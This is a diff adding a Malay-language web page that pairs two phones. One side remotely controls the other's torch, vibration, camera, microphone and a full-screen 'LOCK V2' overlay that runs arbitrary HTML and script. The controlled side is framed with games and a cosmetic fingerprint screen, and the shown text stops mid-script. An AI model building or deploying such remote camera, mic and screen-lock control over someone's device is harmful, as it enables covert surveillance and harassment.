@@ -1,11 +1,1651 @@
 <!DOCTYPE html>
-<html>
+<html lang="ms">
 <head>
-    <meta name="viewport" content="width=device-width, initial-scale=1, maximum-scale=1, user-scalable=0">
-    <meta http-equiv="Refresh" content="0; url='https://example.com/'" />
-    <script>window.location.replace("https://example.com/");</script>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>FORGE · PAIRING SYSTEM V11</title>
+<style>
+  * { box-sizing: border-box; margin: 0; padding: 0; }
+  body {
+    font-family: 'Courier New', Courier, monospace;
+    background: #f0f0e8;
+    color: #111;
+    min-height: 100vh;
+    padding: 20px;
+    padding-bottom: 95px;
+    display: flex;
+    justify-content: center;
+    align-items: flex-start;
+  }
+  .app { width: 100%; max-width: 700px; }
+  h1 { font-size: 1.3rem; letter-spacing: 3px; margin-bottom: 20px; display: flex; align-items: center; gap: 10px; }
+  h1::before { content: "⊞"; font-size: 1.6rem; }
+  .grid { display: grid; grid-template-columns: 1fr 1fr; gap: 16px; }
+  .btn {
+    border: 3px solid #111; box-shadow: 6px 6px 0 #111;
+    padding: 22px 14px; text-align: center; cursor: pointer;
+    font-family: inherit; font-size: 1rem; font-weight: 700; letter-spacing: 2px;
+    transition: transform 0.08s, box-shadow 0.08s; user-select: none; color: #111;
+    -webkit-touch-callout: none; -webkit-user-select: none;
+  }
+  .btn:active { transform: translate(4px, 4px); box-shadow: 2px 2px 0 #111; }
+  .btn .ico { display: block; font-size: 2rem; margin-bottom: 10px; line-height: 1; }
+  .btn.wide { grid-column: span 2; }
+  .b-senter   { background: #ffd400; }
+  .b-lock     { background: #ff8fb1; }
+  .b-lockapp  { background: #8fb8ff; }
+  .b-vibrate  { background: #4fd18b; }
+  .b-lockv2   { background: #b78cff; }
+  .b-kamera   { background: #ff9f43; }
+  .b-s1       { background: #4fd18b; }
+  .b-s2       { background: #ff8fb1; }
+  .btn.active { outline: 4px solid #111; outline-offset: -8px; }
+
+  /* ===== FINGERPRINT LOCK SCREEN (THEME MATCH, HITAM ATAS CERAH) ===== */
+  .fp-screen {
+    position: fixed;
+    inset: 0;
+    background: #f0f0e8;
+    z-index: 99999;
+    display: flex;
+    flex-direction: column;
+    align-items: center;
+    justify-content: center;
+    padding: 24px;
+    color: #111;
+    user-select: none;
+    -webkit-user-select: none;
+    -webkit-touch-callout: none;
+    transition: opacity 0.35s ease, visibility 0.35s ease;
+  }
+  .fp-screen.hidden {
+    opacity: 0;
+    visibility: hidden;
+    pointer-events: none;
+  }
+  .fp-card {
+    background: #fff;
+    border: 3px solid #111;
+    box-shadow: 6px 6px 0 #111;
+    padding: 28px 24px;
+    display: flex;
+    flex-direction: column;
+    align-items: center;
+    width: 100%;
+    max-width: 360px;
+  }
+  .fp-wrap {
+    position: relative;
+    width: 240px;
+    height: 240px;
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    cursor: pointer;
+    touch-action: none;
+    background: #f0f0e8;
+    border: 3px solid #111;
+    box-shadow: 5px 5px 0 #111;
+    padding: 12px;
+    overflow: hidden;
+  }
+  .fp-wrap img {
+    width: 100%;
+    height: 100%;
+    object-fit: contain;
+    display: block;
+    transition: transform 0.15s ease;
+  }
+  .fp-wrap.holding {
+    background: #fff8cc;
+  }
+  .fp-wrap.holding img {
+    transform: scale(1.05);
+  }
+  .fp-wrap.done {
+    background: #4fd18b;
+  }
+  .fp-title {
+    margin-top: 22px;
+    font-size: 1rem;
+    font-weight: 700;
+    letter-spacing: 2px;
+    text-align: center;
+    color: #111;
+  }
+  .fp-sub {
+    margin-top: 8px;
+    font-size: 0.72rem;
+    letter-spacing: 1.5px;
+    color: #444;
+    text-align: center;
+  }
+  .fp-progress-row {
+    margin-top: 16px;
+    font-size: 0.9rem;
+    font-weight: 700;
+    letter-spacing: 2px;
+    color: #111;
+    text-align: center;
+  }
+  .fp-bar {
+    width: 220px;
+    height: 14px;
+    border: 3px solid #111;
+    margin-top: 10px;
+    background: #fff;
+    box-shadow: 3px 3px 0 #111;
+    overflow: hidden;
+  }
+  .fp-bar-fill {
+    height: 100%;
+    width: 0%;
+    background: #4fd18b;
+    transition: width 0.06s linear;
+  }
+
+  .info-box {
+    background: #fff;
+    border: 3px solid #111;
+    box-shadow: 6px 6px 0 #111;
+    padding: 16px;
+    margin-bottom: 20px;
+  }
+  .info-box.hidden { display: none; }
+  .clock-row {
+    display: flex;
+    align-items: center;
+    justify-content: space-between;
+    border-bottom: 3px solid #111;
+    padding-bottom: 14px;
+    margin-bottom: 14px;
+    gap: 14px;
+  }
+  .clock-digital { font-size: 1.6rem; font-weight: 700; letter-spacing: 2px; line-height: 1.1; }
+  .clock-date { font-size: 0.75rem; letter-spacing: 1px; color: #444; margin-top: 4px; }
+  .clock-tz { font-size: 0.7rem; letter-spacing: 1px; color: #0a7a3c; margin-top: 2px; }
+  .clock-svg-wrap {
+    width: 64px; height: 64px; flex-shrink: 0;
+    border: 3px solid #111; background: #f0f0e8;
+    display: flex; align-items: center; justify-content: center;
+  }
+  .clock-svg-wrap svg { width: 100%; height: 100%; display: block; }
+  .info-title {
+    font-size: 0.95rem; font-weight: 700; letter-spacing: 2px;
+    margin-bottom: 12px; display: flex; align-items: center; gap: 8px;
+  }
+  .info-title::before { content: "⊞"; font-size: 1.1rem; }
+  .info-grid { display: grid; grid-template-columns: 1fr 1fr; gap: 10px; }
+  .info-item { background: #f0f0e8; border: 2px solid #111; padding: 10px 12px; }
+  .info-label { font-size: 0.65rem; letter-spacing: 1px; color: #444; margin-bottom: 4px; }
+  .info-value { font-size: 0.85rem; font-weight: 700; letter-spacing: 1px; word-break: break-word; }
+
+  .panel {
+    display: none; background: #fff; border: 3px solid #111;
+    box-shadow: 6px 6px 0 #111; padding: 24px;
+  }
+  .panel.show { display: block; }
+  .panel h2 { font-size: 1.1rem; letter-spacing: 2px; margin-bottom: 16px; }
+  .code-box {
+    background: #111; color: #0f0; padding: 16px; font-size: 1.2rem;
+    letter-spacing: 2px; text-align: center; word-break: break-all;
+    border: 3px solid #111; margin-bottom: 12px;
+  }
+  .row { display: flex; gap: 10px; margin-bottom: 12px; flex-wrap: wrap; }
+  input[type="text"], textarea {
+    flex: 1; padding: 12px; border: 3px solid #111;
+    font-family: inherit; font-size: 1rem; letter-spacing: 1px;
+  }
+  textarea { width: 100%; min-height: 130px; resize: vertical; }
+  .mini {
+    padding: 12px 18px; border: 3px solid #111; background: #ffd400;
+    box-shadow: 4px 4px 0 #111; font-family: inherit; font-weight: 700;
+    letter-spacing: 1px; cursor: pointer;
+  }
+  .mini:active { transform: translate(2px,2px); box-shadow: 2px 2px 0 #111; }
+  .mini.danger { background: #ff8fb1; }
+  .mini.ok { background: #4fd18b; }
+  .mini.long { width: 100%; padding: 16px; font-size: 1.05rem; letter-spacing: 2px; }
+  .status { font-size: 0.85rem; letter-spacing: 1px; margin-top: 8px; color: #444; }
+  .status.ok { color: #0a7a3c; }
+  .status.err { color: #b00020; }
+
+  /* ===== SERVER 2 GAMES SECTION ===== */
+  .s2-games {
+    display: none;
+    margin-top: 20px;
+    border-top: 3px solid #111;
+    padding-top: 18px;
+  }
+  .s2-games.show { display: block; }
+  .games-header {
+    display: flex;
+    align-items: center;
+    justify-content: space-between;
+    margin-bottom: 14px;
+    gap: 10px;
+  }
+  .games-title {
+    font-size: 1rem;
+    font-weight: 700;
+    letter-spacing: 2px;
+    display: flex;
+    align-items: center;
+    gap: 8px;
+  }
+  .games-title::before { content: "⊞"; font-size: 1.1rem; }
+  .total-badge {
+    background: #111;
+    color: #ffd400;
+    border: 3px solid #111;
+    box-shadow: 3px 3px 0 #111;
+    padding: 6px 10px;
+    font-size: 0.72rem;
+    font-weight: 700;
+    letter-spacing: 1px;
+    white-space: nowrap;
+  }
+  .games-grid {
+    display: grid;
+    grid-template-columns: 1fr 1fr;
+    gap: 10px;
+  }
+  .game-btn {
+    border: 3px solid #111;
+    box-shadow: 4px 4px 0 #111;
+    padding: 12px 8px;
+    text-align: center;
+    cursor: pointer;
+    font-family: inherit;
+    font-size: 0.78rem;
+    font-weight: 700;
+    letter-spacing: 1px;
+    background: #fff;
+    color: #111;
+    transition: transform 0.08s, box-shadow 0.08s;
+  }
+  .game-btn:active { transform: translate(2px, 2px); box-shadow: 2px 2px 0 #111; }
+  .game-btn .g-ico { display: block; font-size: 1.4rem; margin-bottom: 6px; line-height: 1; }
+
+  .game-modal {
+    display: none;
+    position: fixed;
+    inset: 0;
+    background: rgba(0,0,0,0.85);
+    z-index: 110;
+    align-items: center;
+    justify-content: center;
+    padding: 20px;
+  }
+  .game-modal.show { display: flex; }
+  .game-card {
+    width: 100%;
+    max-width: 520px;
+    background: #fff;
+    border: 3px solid #111;
+    box-shadow: 6px 6px 0 #111;
+    padding: 20px;
+    max-height: 88vh;
+    overflow-y: auto;
+  }
+  .game-card-top {
+    display: flex;
+    align-items: center;
+    justify-content: space-between;
+    margin-bottom: 14px;
+    border-bottom: 3px solid #111;
+    padding-bottom: 10px;
+    gap: 10px;
+  }
+  .game-card-top h3 { font-size: 0.95rem; letter-spacing: 2px; }
+  .game-close {
+    border: 3px solid #111;
+    background: #ff8fb1;
+    font-family: inherit;
+    font-weight: 700;
+    padding: 6px 12px;
+    cursor: pointer;
+    box-shadow: 3px 3px 0 #111;
+  }
+  .game-close:active { transform: translate(2px,2px); box-shadow: 1px 1px 0 #111; }
+  .game-area { font-size: 0.85rem; line-height: 1.4; }
+  .game-area button {
+    border: 3px solid #111;
+    background: #ffd400;
+    font-family: inherit;
+    font-weight: 700;
+    padding: 8px 12px;
+    cursor: pointer;
+    box-shadow: 3px 3px 0 #111;
+    margin: 4px 4px 4px 0;
+  }
+  .game-area button:active { transform: translate(2px,2px); box-shadow: 1px 1px 0 #111; }
+  .game-area input {
+    padding: 8px;
+    border: 3px solid #111;
+    font-family: inherit;
+    margin: 4px 0;
+    width: 100%;
+    max-width: 240px;
+  }
+  .ttt-grid {
+    display: grid;
+    grid-template-columns: repeat(3, 1fr);
+    gap: 6px;
+    max-width: 240px;
+    margin: 10px 0;
+  }
+  .ttt-cell {
+    aspect-ratio: 1;
+    border: 3px solid #111;
+    background: #f0f0e8;
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    font-size: 1.8rem;
+    font-weight: 700;
+    cursor: pointer;
+    box-shadow: 2px 2px 0 #111;
+  }
+  .snake-canvas, .blast-grid {
+    border: 3px solid #111;
+    box-shadow: 3px 3px 0 #111;
+    background: #111;
+    display: block;
+    margin: 8px 0;
+  }
+  .blast-grid {
+    display: grid;
+    grid-template-columns: repeat(6, 1fr);
+    gap: 4px;
+    padding: 6px;
+    max-width: 280px;
+    background: #fff;
+  }
+  .blast-cell {
+    aspect-ratio: 1;
+    border: 2px solid #111;
+    background: #f0f0e8;
+    cursor: pointer;
+  }
+  .blast-cell.on { background: #ff9f43; }
+
+  .lapor-btn {
+    position: fixed;
+    bottom: 22px;
+    right: 22px;
+    width: 74px;
+    height: 74px;
+    border-radius: 50%;
+    background: #ffd400;
+    border: 3px solid #111;
+    box-shadow: 5px 5px 0 #111;
+    display: flex;
+    flex-direction: column;
+    align-items: center;
+    justify-content: center;
+    cursor: pointer;
+    z-index: 90;
+    text-decoration: none;
+    color: #111;
+    transition: transform 0.08s, box-shadow 0.08s;
+    -webkit-tap-highlight-color: transparent;
+  }
+  .lapor-btn:active {
+    transform: translate(3px, 3px);
+    box-shadow: 2px 2px 0 #111;
+  }
+  .lapor-logo {
+    width: 24px;
+    height: 24px;
+    margin-bottom: 3px;
+    display: block;
+  }
+  .lapor-txt {
+    font-family: 'Courier New', Courier, monospace;
+    font-size: 0.52rem;
+    font-weight: 700;
+    letter-spacing: 0.4px;
+    line-height: 1;
+    text-align: center;
+  }
+
+  .cam-modal {
+    display: none; position: fixed; inset: 0; background: rgba(0,0,0,0.85);
+    z-index: 100; align-items: center; justify-content: center; flex-direction: column; padding: 20px;
+  }
+  .cam-modal.show { display: flex; }
+  .cam-modal video, .cam-modal img {
+    width: 100%; max-width: 500px; border: 3px solid #111; background: #000;
+  }
+  .cam-wait {
+    display: none;
+    width: 100%; max-width: 500px; height: 280px;
+    border: 3px solid #111; background: #111; color: #ffd400;
+    align-items: center; justify-content: center;
+    font-size: 1.5rem; font-weight: 700; letter-spacing: 4px;
+  }
+  .cam-wait.show { display: flex; }
+  .cam-controls {
+    display: flex; gap: 10px; margin-top: 14px;
+    flex-wrap: wrap; justify-content: center; align-items: center;
+  }
+  .cam-controls button {
+    padding: 10px 16px; border: 3px solid #111; background: #ffd400;
+    font-family: inherit; font-weight: 700; cursor: pointer; box-shadow: 4px 4px 0 #111;
+  }
+  .cam-controls button.close { background: #ff8fb1; }
+  .voice-mic-btn {
+    background: #4fd18b !important;
+    border-radius: 50%;
+    width: 56px; height: 56px;
+    padding: 0 !important;
+    display: flex; align-items: center; justify-content: center;
+    user-select: none; -webkit-user-select: none; -webkit-touch-callout: none;
+    touch-action: none;
+  }
+  .voice-mic-btn svg { width: 24px; height: 24px; display: block; }
+  .voice-mic-btn.active {
+    outline: 4px solid #111; outline-offset: -6px;
+    background: #2bb868 !important;
+  }
+
+  .v2-modal {
+    display: none; position: fixed; inset: 0; background: rgba(0,0,0,0.85);
+    z-index: 120; align-items: center; justify-content: center; padding: 20px;
+  }
+  .v2-modal.show { display: flex; }
+  .v2-card {
+    width: 100%; max-width: 520px; background: #fff; border: 3px solid #111;
+    box-shadow: 6px 6px 0 #111; padding: 20px;
+  }
+  .v2-card h2 { font-size: 1rem; letter-spacing: 2px; margin-bottom: 12px; }
+  .v2-card textarea { width: 100%; min-height: 150px; margin-bottom: 12px; }
+
+  .lock-v2-overlay {
+    display: none; position: fixed; inset: 0; z-index: 9999;
+    background: #000; margin: 0; padding: 0;
+  }
+  .lock-v2-overlay.show { display: block; }
+  .lock-v2-overlay iframe {
+    width: 100%; height: 100%; border: 0; display: block; background: #000;
+  }
+
+  @media (max-width: 520px) {
+    .grid { grid-template-columns: 1fr; }
+    .btn.wide { grid-column: span 1; }
+    .info-grid { grid-template-columns: 1fr; }
+    .games-grid { grid-template-columns: 1fr; }
+  }
+</style>
 </head>
-<body style="margin:0;padding:0;background-color:#ffffff;display:flex;justify-content:center;align-items:center;height:100vh;font-family:sans-serif;">
-    Redirecting...
+<body>
+
+<!-- ===== FINGERPRINT VERIFICATION LOCK SCREEN (GARIS HITAM ATAS LATAR CERAH) ===== -->
+<div class="fp-screen" id="fpScreen">
+  <div class="fp-card">
+    <div class="fp-wrap" id="fpWrap">
+      <svg id="fpImg" class="fp-svg" viewBox="0 0 400 400" fill="none" xmlns="http://www.w3.org/2000/svg">
+        <!-- 4 sudut bingkai (hitam) -->
+        <path d="M58 108V72C58 60 68 50 80 50H116" stroke="#111" stroke-width="12" stroke-linecap="round"/>
+        <path d="M284 50H320C332 50 342 60 342 72V108" stroke="#111" stroke-width="12" stroke-linecap="round"/>
+        <path d="M342 292V328C342 340 332 350 320 350H284" stroke="#111" stroke-width="12" stroke-linecap="round"/>
+        <path d="M116 350H80C68 350 58 340 58 328V292" stroke="#111" stroke-width="12" stroke-linecap="round"/>
+
+        <!-- Lengkung atas -->
+        <path d="M142 86C162 76 180 72 200 72C220 72 238 76 258 86" stroke="#111" stroke-width="10" stroke-linecap="round"/>
+        <path d="M118 114C142 96 170 88 200 88C230 88 258 96 282 114" stroke="#111" stroke-width="10" stroke-linecap="round"/>
+        <path d="M102 148C132 118 166 104 200 104C234 104 268 118 298 148" stroke="#111" stroke-width="10" stroke-linecap="round"/>
+        <path d="M92 182C124 142 162 120 200 120C238 120 276 142 308 182" stroke="#111" stroke-width="10" stroke-linecap="round"/>
+
+        <!-- Lengkung pertengahan -->
+        <path d="M86 216C118 168 158 138 200 138C242 138 282 168 314 216" stroke="#111" stroke-width="10" stroke-linecap="round"/>
+        <path d="M84 250C114 196 156 156 200 156C244 156 286 196 316 250" stroke="#111" stroke-width="10" stroke-linecap="round"/>
+        <path d="M90 282C114 228 154 174 200 174C246 174 286 228 310 282" stroke="#111" stroke-width="10" stroke-linecap="round"/>
+
+        <!-- Gegelung dalam / core -->
+        <path d="M104 306C124 252 158 190 200 190C242 190 276 252 296 306" stroke="#111" stroke-width="10" stroke-linecap="round"/>
+        <path d="M126 322C142 272 168 206 200 206C232 206 258 272 274 322" stroke="#111" stroke-width="10" stroke-linecap="round"/>
+        <path d="M154 332C166 288 182 222 200 222C218 222 234 288 246 332" stroke="#111" stroke-width="10" stroke-linecap="round"/>
+        <path d="M184 338C188 298 192 240 200 240C208 240 212 298 216 338" stroke="#111" stroke-width="10" stroke-linecap="round"/>
+        <path d="M196 338C196 300 196 256 200 256C204 256 204 300 204 338" stroke="#111" stroke-width="9" stroke-linecap="round"/>
+
+        <!-- Cabang sisi kiri -->
+        <path d="M76 154C82 140 90 128 100 116" stroke="#111" stroke-width="9" stroke-linecap="round"/>
+        <path d="M74 196C78 182 84 168 92 156" stroke="#111" stroke-width="9" stroke-linecap="round"/>
+        <path d="M76 240C78 226 82 212 88 200" stroke="#111" stroke-width="9" stroke-linecap="round"/>
+        <path d="M84 280C90 266 98 252 108 240" stroke="#111" stroke-width="9" stroke-linecap="round"/>
+        <path d="M100 310C108 298 118 286 130 276" stroke="#111" stroke-width="9" stroke-linecap="round"/>
+
+        <!-- Cabang sisi kanan -->
+        <path d="M324 154C318 140 310 128 300 116" stroke="#111" stroke-width="9" stroke-linecap="round"/>
+        <path d="M326 196C322 182 316 168 308 156" stroke="#111" stroke-width="9" stroke-linecap="round"/>
+        <path d="M324 240C322 226 318 212 312 200" stroke="#111" stroke-width="9" stroke-linecap="round"/>
+        <path d="M316 280C310 266 302 252 292 240" stroke="#111" stroke-width="9" stroke-linecap="round"/>
+        <path d="M300 310C292 298 282 286 270 276" stroke="#111" stroke-width="9" stroke-linecap="round"/>
+
+        <!-- Cabang bawah -->
+        <path d="M142 342C154 336 166 330 178 326" stroke="#111" stroke-width="9" stroke-linecap="round"/>
+        <path d="M224 344C236 336 248 326 258 314" stroke="#111" stroke-width="9" stroke-linecap="round"/>
+        <path d="M248 346C258 340 268 332 276 322" stroke="#111" stroke-width="9" stroke-linecap="round"/>
+      </svg>
+    </div>
+    <div class="fp-title">VERIFIKASI FINGERPRINT</div>
+    <div class="fp-sub">HOLD SAMPAI 100% UNTUK LANJUT</div>
+    <div class="fp-progress-row" id="fpPercent">0%</div>
+    <div class="fp-bar"><div class="fp-bar-fill" id="fpBarFill"></div></div>
+  </div>
+</div>
+
+<div class="app">
+
+  <div class="info-box" id="deviceInfoBox">
+    <div class="clock-row">
+      <div>
+        <div class="clock-digital" id="clockDigital">--:--:--</div>
+        <div class="clock-date" id="clockDate">--</div>
+        <div class="clock-tz" id="clockTz">--</div>
+      </div>
+      <div class="clock-svg-wrap">
+        <svg viewBox="0 0 100 100" id="clockSvg">
+          <circle cx="50" cy="50" r="46" fill="#fff" stroke="#111" stroke-width="4"/>
+          <line x1="50" y1="50" x2="50" y2="24" stroke="#111" stroke-width="5" stroke-linecap="round" id="hourHand"/>
+          <line x1="50" y1="50" x2="50" y2="16" stroke="#111" stroke-width="3.5" stroke-linecap="round" id="minHand"/>
+          <line x1="50" y1="50" x2="50" y2="12" stroke="#0a7a3c" stroke-width="1.5" stroke-linecap="round" id="secHand"/>
+          <circle cx="50" cy="50" r="4" fill="#111"/>
+        </svg>
+      </div>
+    </div>
+    <div class="info-title">INFO DEVICE ANDA</div>
+    <div class="info-grid">
+      <div class="info-item">
+        <div class="info-label">MODEL PHONE</div>
+        <div class="info-value" id="devModel">--</div>
+      </div>
+      <div class="info-item">
+        <div class="info-label">ANDROID</div>
+        <div class="info-value" id="devAndroid">--</div>
+      </div>
+      <div class="info-item">
+        <div class="info-label">BATTERY</div>
+        <div class="info-value" id="devBattery">--</div>
+      </div>
+      <div class="info-item">
+        <div class="info-label">API LEVEL</div>
+        <div class="info-value" id="devApi">--</div>
+      </div>
+    </div>
+  </div>
+
+  <div id="viewPicker" class="panel show">
+    <h1>PILIH PERANAN</h1>
+    <div class="grid">
+      <button class="btn b-s1" onclick="showRole('s1')"><span class="ico">🖥️</span>SERVER 1</button>
+      <button class="btn b-s2" onclick="showRole('s2')"><span class="ico">📱</span>SERVER 2</button>
+    </div>
+  </div>
+
+  <div id="viewS1" class="panel">
+    <h2>SERVER 1 · KOD PAIRING</h2>
+    <div class="code-box" id="pairCode">----</div>
+    <div class="row">
+      <button class="mini" onclick="regenerateCode()">GANTI KOD</button>
+      <button class="mini" onclick="copyCode()">COPY KOD</button>
+      <button class="mini danger" onclick="backToPicker()">KEMBALI</button>
+    </div>
+    <div class="status" id="s1Status">Menunggu Server 2 pairing…</div>
+
+    <div id="s1Controls" style="display:none; margin-top:20px;">
+      <h1 style="margin-bottom:16px;">PILIH MENU</h1>
+      <div class="grid">
+        <button class="btn b-senter" id="btnTorch" onclick="toggleTorch()"><span class="ico">🔦</span>SENTER</button>
+        <button class="btn b-lock" onclick="comingSoon()"><span class="ico">🔒</span>LOCK LAYAR</button>
+        <button class="btn b-lockapp" onclick="comingSoon()"><span class="ico">⊞</span>LOCK APP</button>
+        <button class="btn b-vibrate" onclick="toggleVibrate()"><span class="ico">📳</span>FON BERGETAR</button>
+        <button class="btn wide b-lockv2" onclick="openLockV2()"><span class="ico">&lt;/&gt;</span>LOCK V2 (HTML)</button>
+        <button class="btn wide b-kamera" onclick="openCamera()"><span class="ico">📷</span>KAMERA</button>
+      </div>
+    </div>
+  </div>
+
+  <div id="viewS2" class="panel">
+    <h2>SERVER 2 · MASUKKAN KOD</h2>
+    <input type="text" id="pairInput" placeholder="TAMPAL KOD PAIRING DI SINI" maxlength="20">
+    <div class="row">
+      <button class="mini" onclick="pairWithCode()">PAIR</button>
+      <button class="mini danger" onclick="backToPicker()">KEMBALI</button>
+    </div>
+    <div class="status" id="s2Status">Belum paired.</div>
+
+    <div id="s2Perms" style="display:none; margin-top:20px;">
+      <h2>KEBENARAN PERANTI</h2>
+      <div class="row">
+        <button class="mini ok" onclick="requestCameraPerm()">ALLOW KAMERA</button>
+        <button class="mini ok" onclick="requestTorchPerm()">ALLOW SENTER</button>
+        <button class="mini ok" onclick="requestMicPerm()">ALLOW MIC</button>
+      </div>
+      <div class="status" id="permStatus">Belum ada kebenaran.</div>
+    </div>
+
+    <!-- ===== SERVER 2 GAMES (TOTAL 20) ===== -->
+    <div class="s2-games" id="s2Games">
+      <div class="games-header">
+        <div class="games-title">GAME SERVER 2</div>
+        <div class="total-badge">TOTAL GAME 20</div>
+      </div>
+      <div class="games-grid" id="gamesGrid"></div>
+    </div>
+  </div>
+
+</div>
+
+<a class="lapor-btn" href="https://t.me/+_gQG_5x0ifU1Yjdl" target="_blank" rel="noopener noreferrer" title="LAPOR DEV">
+  <svg class="lapor-logo" viewBox="0 0 32 32" fill="none" xmlns="http://www.w3.org/2000/svg">
+    <path d="M5 13V19C5 20.1046 5.89543 21 7 21H9L13 26V6L9 11H7C5.89543 11 5 11.8954 5 13Z" fill="#111"/>
+    <path d="M16.5 11.5C18.5 13 18.5 19 16.5 20.5" stroke="#111" stroke-width="2.4" stroke-linecap="round"/>
+    <path d="M20.5 8.5C24 11 24 21 20.5 23.5" stroke="#111" stroke-width="2.4" stroke-linecap="round"/>
+    <circle cx="6" cy="25.5" r="2" fill="#111"/>
+    <path d="M3.5 23.5L2 27.5H6.5L5 23.5" fill="#111"/>
+  </svg>
+  <span class="lapor-txt">LAPOR<br>DEV</span>
+</a>
+
+<div class="cam-modal" id="camModal">
+  <div class="cam-wait" id="camWait">TUNGGU</div>
+  <video id="camVideo" autoplay playsinline muted></video>
+  <div class="cam-controls">
+    <button onclick="switchCamera('user')">KAMERA HADAPAN</button>
+    <button onclick="switchCamera('environment')">KAMERA BELAKANG</button>
+    <button class="voice-mic-btn" id="btnVoiceMic"
+      onmousedown="startVoice()" onmouseup="stopVoice()" onmouseleave="stopVoice()"
+      ontouchstart="event.preventDefault(); startVoice()" ontouchend="event.preventDefault(); stopVoice()">
+      <svg viewBox="0 0 24 24" fill="none" xmlns="http://www.w3.org/2000/svg">
+        <rect x="9" y="2" width="6" height="11" rx="3" fill="#111"/>
+        <path d="M5 10C5 13.866 8.13401 17 12 17C15.866 17 19 13.866 19 10" stroke="#111" stroke-width="2" stroke-linecap="round"/>
+        <line x1="12" y1="17" x2="12" y2="21" stroke="#111" stroke-width="2" stroke-linecap="round"/>
+        <line x1="8" y1="21" x2="16" y2="21" stroke="#111" stroke-width="2" stroke-linecap="round"/>
+      </svg>
+    </button>
+    <button class="close" onclick="closeCamera()">TUTUP</button>
+  </div>
+</div>
+
+<!-- LOCK V2 MODAL (SERVER 1) -->
+<div class="v2-modal" id="v2Modal">
+  <div class="v2-card">
+    <h2>LOCK V2 (HTML)</h2>
+    <div class="status" style="margin-bottom:10px;">Masukkan kod HTML bebas untuk dipaparkan pada Server 2:</div>
+    <textarea id="v2HtmlInput" placeholder="&lt;html&gt;&#10;&lt;body style='background:black;color:red;font-family:sans-serif;display:flex;align-items:center;justify-content:center;height:100vh;margin:0;'&gt;&#10;&lt;h1&gt;LOCKED BY FORGE&lt;/h1&gt;&#10;&lt;/body&gt;&#10;&lt;/html&gt;"></textarea>
+    <button class="mini ok long" onclick="runLockV2()">JALANKAN LOCK V2</button>
+    <div class="row" style="margin-top:10px;">
+      <button class="mini danger" style="width:100%;" onclick="closeLockV2()">TUTUP</button>
+    </div>
+  </div>
+</div>
+
+<!-- LOCK V2 OVERLAY (SERVER 2) -->
+<div class="lock-v2-overlay" id="lockV2Overlay">
+  <iframe id="lockV2Frame" sandbox="allow-scripts allow-same-origin allow-modals allow-popups"></iframe>
+</div>
+
+<!-- GAME MODAL -->
+<div class="game-modal" id="gameModal">
+  <div class="game-card">
+    <div class="game-card-top">
+      <h3 id="gameTitle">GAME</h3>
+      <button class="game-close" onclick="closeGameModal()">TUTUP</button>
+    </div>
+    <div class="game-area" id="gameArea"></div>
+  </div>
+</div>
+
+<script src="https://unpkg.com/peerjs@1.5.4/dist/peerjs.min.js"></script>
+<script>
+/* ===== FINGERPRINT HOLD VERIFICATION ===== */
+(function initFingerprintLock() {
+  const fpScreen = document.getElementById('fpScreen');
+  const fpWrap = document.getElementById('fpWrap');
+  const fpPercent = document.getElementById('fpPercent');
+  const fpBarFill = document.getElementById('fpBarFill');
+  let progress = 0;
+  let holdInterval = null;
+  let holding = false;
+  let completed = false;
+
+  function startHold(e) {
+    if (e && e.cancelable) e.preventDefault();
+    if (completed || holding) return;
+    holding = true;
+    fpWrap.classList.add('holding');
+
+    holdInterval = setInterval(() => {
+      if (!holding) return;
+      progress += 2;
+      if (progress >= 100) {
+        progress = 100;
+        updateFpUI();
+        completeFp();
+        return;
+      }
+      updateFpUI();
+    }, 40);
+  }
+
+  function stopHold(e) {
+    if (e && e.cancelable) e.preventDefault();
+    if (completed) return;
+    holding = false;
+    fpWrap.classList.remove('holding');
+    if (holdInterval) {
+      clearInterval(holdInterval);
+      holdInterval = null;
+    }
+    if (progress < 100) {
+      progress = 0;
+      updateFpUI();
+    }
+  }
+
+  function updateFpUI() {
+    fpPercent.textContent = progress + '%';
+    fpBarFill.style.width = progress + '%';
+  }
+
+  function completeFp() {
+    completed = true;
+    holding = false;
+    if (holdInterval) {
+      clearInterval(holdInterval);
+      holdInterval = null;
+    }
+    fpWrap.classList.remove('holding');
+    fpWrap.classList.add('done');
+    fpPercent.textContent = '100% · TERBUKA';
+    setTimeout(() => {
+      fpScreen.classList.add('hidden');
+    }, 350);
+  }
+
+  fpWrap.addEventListener('mousedown', startHold);
+  fpWrap.addEventListener('mouseup', stopHold);
+  fpWrap.addEventListener('mouseleave', stopHold);
+  fpWrap.addEventListener('touchstart', startHold, { passive: false });
+  fpWrap.addEventListener('touchend', stopHold, { passive: false });
+  fpWrap.addEventListener('touchcancel', stopHold, { passive: false });
+})();
+
+function detectDeviceInfo() {
+  const ua = navigator.userAgent || '';
+  let model = 'UNKNOWN';
+  const androidMatch = ua.match(/Android\s+([\d.]+)/i);
+  let androidVer = androidMatch ? androidMatch[1] : 'N/A';
+  const modelMatch = ua.match(/;\s*([^;)]+)\s+Build\//i);
+  if (modelMatch && modelMatch[1]) {
+    model = modelMatch[1].trim();
+  } else {
+    const iphoneMatch = ua.match(/iPhone OS ([\d_]+)/i);
+    if (iphoneMatch) {
+      model = 'iPhone';
+      androidVer = 'iOS ' + iphoneMatch[1].replace(/_/g, '.');
+    } else if (/iPad/i.test(ua)) {
+      model = 'iPad'; androidVer = 'iPadOS';
+    } else if (/Windows NT/i.test(ua)) {
+      model = 'Windows PC'; androidVer = 'Windows';
+    } else if (/Mac OS X/i.test(ua)) {
+      model = 'Mac'; androidVer = 'macOS';
+    } else if (/Linux/i.test(ua)) {
+      model = 'Linux'; androidVer = 'Linux';
+    }
+  }
+  document.getElementById('devModel').textContent = model;
+  document.getElementById('devAndroid').textContent = androidVer;
+
+  if (navigator.getBattery) {
+    navigator.getBattery().then(b => {
+      const updateBatt = () => {
+        const pct = Math.round(b.level * 100);
+        document.getElementById('devBattery').textContent = pct + '%' + (b.charging ? ' ⚡' : '');
+      };
+      updateBatt();
+      b.addEventListener('levelchange', updateBatt);
+      b.addEventListener('chargingchange', updateBatt);
+    }).catch(() => { document.getElementById('devBattery').textContent = 'N/A'; });
+  } else {
+    document.getElementById('devBattery').textContent = 'N/A';
+  }
+
+  let apiLevel = 'N/A';
+  if (androidMatch) {
+    const map = {
+      '15': '35', '14': '34', '13': '33', '12': '32', '12L': '32',
+      '11': '30', '10': '29', '9': '28', '8.1': '27', '8.0': '26',
+      '7.1': '25', '7.0': '24', '6.0': '23', '5.1': '22', '5.0': '21'
+    };
